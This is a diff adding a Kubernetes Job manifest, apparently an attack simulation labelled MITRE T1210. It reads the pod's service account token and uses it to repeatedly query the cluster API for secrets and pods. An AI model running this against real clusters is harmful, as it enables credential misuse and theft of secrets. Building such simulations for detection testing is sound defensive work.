@@ -1,0 +1,34 @@
+# T1210 - Exploitation of Remote Services (via token de Service Account):
+# usa o token de um SA com privilégios para interagir com a API do K8s
+# (movimento lateral em direção ao plano de controle).
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: api-token-attack
+  namespace: attacks
+spec:
+  backoffLimit: 0
+  activeDeadlineSeconds: 120
+  template:
+    spec:
+      restartPolicy: Never
+      serviceAccountName: attacker
+      containers:
+        - name: api-token
+          image: curlimages/curl
+          imagePullPolicy: IfNotPresent
+          command:
+            - /bin/sh
+            - -c
+            - |
+              TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+              NAMESPACE=$(cat /var/run/secrets/kubernetes.io/serviceaccount/namespace)
+              CA=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
+              END=$(( $(date +%s) + 45 ))
+              while [ "$(date +%s)" -lt "$END" ]; do
+                curl -sk --max-time 5 -H "Authorization: Bearer $TOKEN" \
+                  --cacert "$CA" "https://kubernetes.default.svc/api/v1/namespaces/$NAMESPACE/secrets" > /dev/null
+                curl -sk --max-time 5 -H "Authorization: Bearer $TOKEN" \
+                  --cacert "$CA" "https://kubernetes.default.svc/api/v1/namespaces/default/pods" > /dev/null
+                sleep 2
+              done
